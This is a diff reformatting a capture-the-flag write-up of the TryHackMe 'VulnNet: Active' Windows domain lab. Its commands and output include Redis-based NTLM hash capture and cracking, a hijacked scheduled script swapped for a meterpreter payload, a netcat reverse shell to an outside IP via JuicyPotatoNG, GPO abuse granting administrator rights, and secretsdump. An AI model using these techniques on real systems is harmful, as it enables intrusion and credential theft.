@@ -1,14 +1,16 @@
-# VulnNet: Active
+# VulnNet Active
+
+## VulnNet: Active
 
 [VulnNet: Active](https://tryhackme.com/room/vulnnetactive)
 
-# Nmap :
+## Nmap :
 
-## Tcp Scan :
+### Tcp Scan :
 
-- we have `-sCV` for finding version info of the services and running standard scripts from nmap on them
-- we have `-p-` for scanning every port
-- we have `-v` for turning verbose `on`
+* we have `-sCV` for finding version info of the services and running standard scripts from nmap on them
+* we have `-p-` for scanning every port
+* we have `-v` for turning verbose `on`
 
 ```
 └─# nmap 10.49.163.212 -sCV -v -p-
@@ -41,18 +43,18 @@ Host script results:
 |_clock-skew: -1s
 ```
 
-# Tcp Services :
+## Tcp Services :
 
-## rpc :
+### rpc :
 
 ```
 └─# rpcclient 10.49.163.212 -N
 Cannot connect to server.  Error was NT_STATUS_LOGON_FAILURE
 ```
 
-- We get Nothing!
+* We get Nothing!
 
-## Smb :
+### Smb :
 
 ```
 └─# smbclient -L //10.49.163.212/ -N
@@ -70,25 +72,24 @@ session setup failed: NT_STATUS_LOGON_FAILURE
 
 ```
 
-- We get Nothing!
+* We get Nothing!
 
-## Redis :
+### Redis :
 
 [6379 - Pentesting redis - MichalSzalkowski.com](https://michalszalkowski.com/pentesting-ports/6379-redis/)
 
-![                                   Exploit on how to get NTLM v2 hash for Enterprise Security on redis 2.8.2402](image.png)
+![Exploit on how to get NTLM v2 hash for Enterprise Security on redis 2.8.2402](<../../.gitbook/assets/image (5).png>)
 
+#### exploit :
 
-### exploit :
-
-#### Redis-cli :
+**Redis-cli :**
 
 ```
 ─$ redis-cli -h 10.49.163.212 eval "dofile('//<your-ip>/test')" 0
 (error) ERR Error running script (call to f_486b57eedb0e620299c513258dea6919faf4459b): @user_script:1: cannot open //192.168.138.204/test: Permission denied
 ```
 
-#### Responder :
+**Responder :**
 
 ```
 └─# responder -I tun0 -dPv
@@ -168,7 +169,7 @@ session setup failed: NT_STATUS_LOGON_FAILURE
 
 ```
 
-#### hashcat :
+**hashcat :**
 
 ```
 └─# hashcat -m 5600 -a 0 hash.txt /usr/share/wordlists/rockyou.txt -O --potfile-disable
@@ -244,11 +245,11 @@ Started: Sat Nov  7 15:02:22 2026
 Stopped: Sat Nov  7 15:02:24 2026
 ```
 
-# Enumeration with creds :
+## Enumeration with creds :
 
-## Smb :
+### Smb :
 
-### Smbclient :
+#### Smbclient :
 
 ```
 └─# smbclient -L //10.49.163.212/ -U Vulnnet/ENTERPRISE-SECURITY
@@ -267,7 +268,7 @@ do_connect: Connection to 10.49.163.212 failed (Error NT_STATUS_RESOURCE_NAME_NO
 Unable to connect with SMB1 -- no workgroup available
 ```
 
-### Smbmap :
+#### Smbmap :
 
 ```
 └─# smbmap -u enterprise-security -p sand_0873959498 -d vulnnet.local -H 10.49.163.212 -r
@@ -343,9 +344,9 @@ SMBMap - Samba Share Enumerator v1.10.7 | Shawn Evans - ShawnDEvans@gmail.com
 [*] Closed 1 connections
 ```
 
-## rpc :
+### rpc :
 
-### rpcclient :
+#### rpcclient :
 
 ```
 └─# rpcclient 10.49.163.212 -U Vulnnet/ENTERPRISE-SECURITY
@@ -360,7 +361,7 @@ user:[tony-skid] rid:[0x451]
 rpcclient $> exit
 ```
 
-- We create a users file
+* We create a users file
 
 ```
 └─# cat users.txt
@@ -372,7 +373,7 @@ jack-goldenhand
 tony-skid
 ```
 
-### enum4linux-ng
+#### enum4linux-ng
 
 ```
 └─# enum4linux-ng -A -u 'ENTERPRISE-SECURITY' -p 'sand_0873959498' 10.49.163.212
@@ -728,9 +729,9 @@ Domain logoff information:
 Completed after 42.75 seconds
 ```
 
-## Kerberos :
+### Kerberos :
 
-### Kerbrute :
+#### Kerbrute :
 
 ```
 └─# kerbrute userenum users.txt -d vulnnet.local --dc 10.49.163.212
@@ -753,19 +754,19 @@ Version: dev (9cfb81e) - 11/07/26 - Ronnie Flathers @ropnop
 2026/11/07 15:25:45 >  Done! Tested 6 usernames (4 valid) in 0.088 seconds
 ```
 
-- No asrep roasting :(
+* No asrep roasting :(
 
-# Shell as Enterprise-Security
+## Shell as Enterprise-Security
 
-- We got this file on the share `Enterprise-Share`
+* We got this file on the share `Enterprise-Share`
 
 ```
 └─# cat PurgeIrrelevantData_1826.ps1
 rm -Force C:\Users\Public\Documents\* -ErrorAction SilentlyContinue
 ```
 
-- This could be a task based upon the cmd it contains
-- So we replace it with a msfvenom reverse shell
+* This could be a task based upon the cmd it contains
+* So we replace it with a msfvenom reverse shell
 
 ```
 └─# cat PurgeIrrelevantData_1826.ps1
@@ -782,7 +783,7 @@ smb: \> exit
 
 ```
 
-- The msfvenom payload created by
+* The msfvenom payload created by
 
 ```
 └─# msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.48.137.46 LPORT=8888 -f exe -o rev_shell.exe
@@ -794,7 +795,7 @@ Final size of exe file: 7680 bytes
 Saved as: rev_shell.exe
 ```
 
-- We have running python http server in that directory where we have msfvencom payload
+* We have running python http server in that directory where we have msfvencom payload
 
 ```
 └─# python -m http.server 1111
@@ -802,8 +803,8 @@ Serving HTTP on 0.0.0.0 port 1111 (http://0.0.0.0:1111/) ...
 10.48.137.46 - - [07/Nov/2026 15:46:33] "GET /rev_shell.exe HTTP/1.1" 200 -
 ```
 
-- We see that a http request was made
-- We get out shell
+* We see that a http request was made
+* We get out shell
 
 ```
 └─# msfconsole -q
@@ -824,7 +825,7 @@ meterpreter > getuid
 Server username: VULNNET\enterprise-security
 ```
 
-- We get our user flag
+* We get our user flag
 
 ```
 C:\Users\enterprise-security\Desktop>type user.txt
@@ -832,9 +833,9 @@ type user.txt
 THM{<Redacted>}
 ```
 
-# Enumerating with Enterprise-Security user
+## Enumerating with Enterprise-Security user
 
-- We upload SharpHound.exe , LaZagne.exe ,  winPEASx64.exe ,  JuicyPotatoNG.exe , Snaffler.exe , nc.exe
+* We upload SharpHound.exe , LaZagne.exe , winPEASx64.exe , JuicyPotatoNG.exe , Snaffler.exe , nc.exe
 
 ```
 meterpreter > upload LaZagne.exe
@@ -861,7 +862,7 @@ meterpreter > upload nc.exe
 [*] Completed  : /home/akhilbangaru/Downloads/nc.exe -> nc.exe
 ```
 
-## LaZagne
+### LaZagne
 
 ```
 C:\Users\enterprise-security\Downloads>LaZagne.exe all
@@ -882,7 +883,7 @@ elapsed time = 3.147597074508667
 
 ```
 
-## Snaffler :
+### Snaffler :
 
 ```
 Snaffler.exe -s
@@ -994,9 +995,9 @@ Snaffler out.
 I snaffled 'til the snafflin was done.
 ```
 
-## SharpHound :
+### SharpHound :
 
-- We run SharpHound on the system and download the zip file using metasploit `download` cmd
+* We run SharpHound on the system and download the zip file using metasploit `download` cmd
 
 ```
 C:\Users\enterprise-security\Downloads>SharpHound.exe -c all
@@ -1055,31 +1056,31 @@ meterpreter > download 20261107034711_BloodHound.zip
 meterpreter >
 ```
 
-- We injest the data in bloodhound
-- We see the domain users and we add `Enterprise-Security` used to `pwned`
+* We injest the data in bloodhound
+* We see the domain users and we add `Enterprise-Security` used to `pwned`
 
-![                                                                                     All Domain Users](image%201.png)
+![All Domain Users](<../../.gitbook/assets/image 1 (5).png>)
 
-- We also find `Generic Write` perms on a `GPO`
+* We also find `Generic Write` perms on a `GPO`
 
-![                                                      Generic Write Perms on the GPO SECURITY-POL-VN](image%202.png)
+![Generic Write Perms on the GPO SECURITY-POL-VN](<../../.gitbook/assets/image 2 (5).png>)
 
-- We also check for any kerberoastable accounts using the cipher
+* We also check for any kerberoastable accounts using the cipher
 
 ```markdown
 MATCH (n:User) WHERE n.hasspn = true AND n.name
 ENDS WITH '@VULNNET. LOCAL' RETURN n
 ```
 
-![                                                            Finding Kerberoastable Users](image%203.png)
+![Finding Kerberoastable Users](<../../.gitbook/assets/image 3 (5).png>)
 
-- no kerberoastable account
+* no kerberoastable account
 
-# Shell as nt authority\system :
+## Shell as nt authority\system :
 
-- There are three ways you could get `nt authority\system` shell
+* There are three ways you could get `nt authority\system` shell
 
-## 1.JuicyPotatoNG
+### 1.JuicyPotatoNG
 
 ```
 C:\Users\enterprise-security\Downloads>whoami /all
@@ -1127,14 +1128,14 @@ User claims unknown.
 Kerberos support for Dynamic Access Control on this device has been disabled.
 ```
 
-- We see that we have `SeImpersonatePrivilege` we could try exploiting it by `JuicyPotatoNG`
+* We see that we have `SeImpersonatePrivilege` we could try exploiting it by `JuicyPotatoNG`
 
 ```
 C:\Users\enterprise-security\Downloads>JuicyPotatoNG.exe -p "C:\Windows\System32\cmd.exe" -a "/c C:\Users\enterprise-security\Downloads\nc.exe 192.168.138.204 4444 -e cmd.exe" -t *
 JuicyPotatoNG.exe -p "C:\Windows\System32\cmd.exe" -a "/c C:\Users\enterprise-security\Downloads\nc.exe 192.168.138.204 4444 -e cmd.exe" -t *
 ```
 
-- We get shell as nt authority\system
+* We get shell as nt authority\system
 
 ```
 └─# rlwrap nc -nlvp 4444
@@ -1148,10 +1149,10 @@ whoami
 nt authority\system
 ```
 
-## 2.Printnightmare :
+### 2.Printnightmare :
 
-- Using wesng tool we indentified plenty of critical vulnerabilities
-- First we need the output of the systeminfo
+* Using wesng tool we indentified plenty of critical vulnerabilities
+* First we need the output of the systeminfo
 
 ```
 C:\Users\enterprise-security\Downloads>systeminfo
@@ -1207,13 +1208,13 @@ Network Card(s):           1 NIC(s) Installed.
 Hyper-V Requirements:      A hypervisor has been detected. Features required for Hyper-V will not be displayed.
 ```
 
-- we create systeminfo.txt with contents of systeminfo and run `wes`
+* we create systeminfo.txt with contents of systeminfo and run `wes`
 
 ```
 └─# python3 wes.py systeminfo.txt -s critical
 ```
 
-- which gave
+* which gave
 
 ```
 [-] Missing patches: 16
@@ -1239,8 +1240,8 @@ Hyper-V Requirements:      A hypervisor has been detected. Features required for
 [+] Done. Displaying 481 of the 6150 vulnerabilities found.
 ```
 
-- 481 critical vulnerabilities
-- which contains famous `print nightmare`
+* 481 critical vulnerabilities
+* which contains famous `print nightmare`
 
 ```
 Date: 20230613
@@ -1254,18 +1255,18 @@ Impact: Remote Code Execution
 Exploits: http://packetstormsecurity.com/files/167261/Print-Spooler-Remote-DLL-Injection.html, https://www.vicarius.io/vsociety/posts/cve-2021-34527-printnightmare-detection-script, https://www.vicarius.io/vsociety/posts/cve-2021-34527-printnightmare-mitigation-script
 ```
 
-- We could aslo use a python script from
+* We could aslo use a python script from
 
-[https://github.com/cybersecurityworks553/CVE-2021-1675_PrintNightMare/blob/main/detectprintnightmare.py](https://github.com/cybersecurityworks553/CVE-2021-1675_PrintNightMare/blob/main/detectprintnightmare.py)
+[https://github.com/cybersecurityworks553/CVE-2021-1675\_PrintNightMare/blob/main/detectprintnightmare.py](https://github.com/cybersecurityworks553/CVE-2021-1675_PrintNightMare/blob/main/detectprintnightmare.py)
 
-- we test the dc
+* we test the dc
 
 ```
 └─# python3 detectprintnightmare.py -t 10.48.137.46
 10.48.137.46 is Vulnerable to CVE-2021-1675
 ```
 
-- We could also confirm by using the tool `impacket-rpcdump`
+* We could also confirm by using the tool `impacket-rpcdump`
 
 ```
 └─# impacket-rpcdump @10.48.137.46 | egrep 'MS-RPRN|MS-PAR'
@@ -1273,14 +1274,14 @@ Protocol: [MS-RPRN]: Print System Remote Protocol
 Protocol: [MS-PAR]: Print System Asynchronous Remote Protocol
 ```
 
-## 3.The Intended Way
+### 3.The Intended Way
 
-- We could abuse the `Generic Write` perms on the gpo `SECURITY-POL-VN`
+* We could abuse the `Generic Write` perms on the gpo `SECURITY-POL-VN`
 
-![Bloodhound Procedure for abusing Generic all Perms on a GPO](image%204.png)
+![Bloodhound Procedure for abusing Generic all Perms on a GPO](<../../.gitbook/assets/image 4 (5).png>)
 
-- We try the linux way to abuse this given in bloodhound itself
-- First we need to add domain to /etc/hosts
+* We try the linux way to abuse this given in bloodhound itself
+* First we need to add domain to /etc/hosts
 
 ```
 └─# nxc smb 10.48.165.162 --generate-hosts-file hosts.txt
@@ -1292,7 +1293,7 @@ SMB         10.48.165.162   445    VULNNET-BC3TCK1  [*] Windows 10 / Server 2019
 └─# echo '10.48.165.162     VULNNET-BC3TCK1.vulnnet.local vulnnet.local VULNNET-BC3TCK1' >> /etc/hosts
 ```
 
-- We modify the file `Scheduled_task_add.ini`
+* We modify the file `Scheduled_task_add.ini`
 
 ```
 └─# cat Scheduled_task_add.ini
@@ -1309,7 +1310,7 @@ arguments = /c "net localgroup Administrators vulnnet.local\enterprise-security 
 filters = [{ "operator": "AND", "type": "Computer Name", "value": "VULNNET-BC3TCK1SHNQ.vulnnet.local"}]
 ```
 
-- Then we run `gpb.py`
+* Then we run `gpb.py`
 
 ```
 └─# uv run python gpb.py gpo inject -d "vulnnet.local" --dc "VULNNET-BC3TCK1.vulnnet.local" -u "Enterprise-Security" -p "sand_0873959498" -m Scheduled_task_add.ini -n "SECUTIY-POL-VN"
@@ -1337,8 +1338,8 @@ Traceback (most recent call last):
 ldap3.core.exceptions.LDAPSocketOpenError: invalid server address
 ```
 
-- We get a Ldap Error since Ldap isn’t open on the dc we need to abuse this on windows
-- We upload `SharpGPOAbuse.exe` to the system using meterpreter
+* We get a Ldap Error since Ldap isn’t open on the dc we need to abuse this on windows
+* We upload `SharpGPOAbuse.exe` to the system using meterpreter
 
 ```
 meterpreter > upload SharpGPOAbuse.exe
@@ -1347,13 +1348,13 @@ meterpreter > upload SharpGPOAbuse.exe
 [*] Completed  : /home/akhilbangaru/Downloads/SharpGPOAbuse.exe -> SharpGPOAbuse.exe
 ```
 
-- We see this hacktricks article on how to escalate
+* We see this hacktricks article on how to escalate
 
 [Abusing Active Directory ACLs/ACEs - HackTricks](https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/acl-persistence-abuse/index.html?highlight=sharpgpo#sharpgpoabuse---abuse-gpo)
 
-![                                                              Hacktricks showing how to abuse a GPO you own](image%205.png)
+![Hacktricks showing how to abuse a GPO you own](<../../.gitbook/assets/image 5 (5).png>)
 
-- We exploit!
+* We exploit!
 
 ```
 PS C:\Users\enterprise-security\Downloads> .\SharpGPOAbuse.exe --AddComputerTask --TaskName "pwned" --Author "NT AUTHORITY\SYSTEM" --Command "cmd.exe" --Arguments "/c net localgroup Administrators ""vulnnet.local\Enterprise-Security"" /add" --GPOName "SECURITY-POL-VN"
@@ -1375,7 +1376,7 @@ Computer Policy update has completed successfully.
 User Policy update has completed successfully.
 ```
 
-- We confirm by checking localadmins group
+* We confirm by checking localadmins group
 
 ```
 PS C:\Users\enterprise-security\Downloads> net localgroup administrators
@@ -1393,7 +1394,7 @@ enterprise-security
 The command completed successfully.
 ```
 
-- We get our `system` flag
+* We get our `system` flag
 
 ```
 └─# impacket-psexec Enterprise-Security:'sand_0873959498'@10.48.165.162
@@ -1415,7 +1416,7 @@ C:\Users\Administrator\Desktop> type system.txt
 THM{<Redacted>}
 ```
 
-# SecretsDump For Fun!
+## SecretsDump For Fun!
 
 ```
 └─$ impacket-secretsdump vulnnet.local/enterprise-security:'sand_0873959498'@10.48.165.162
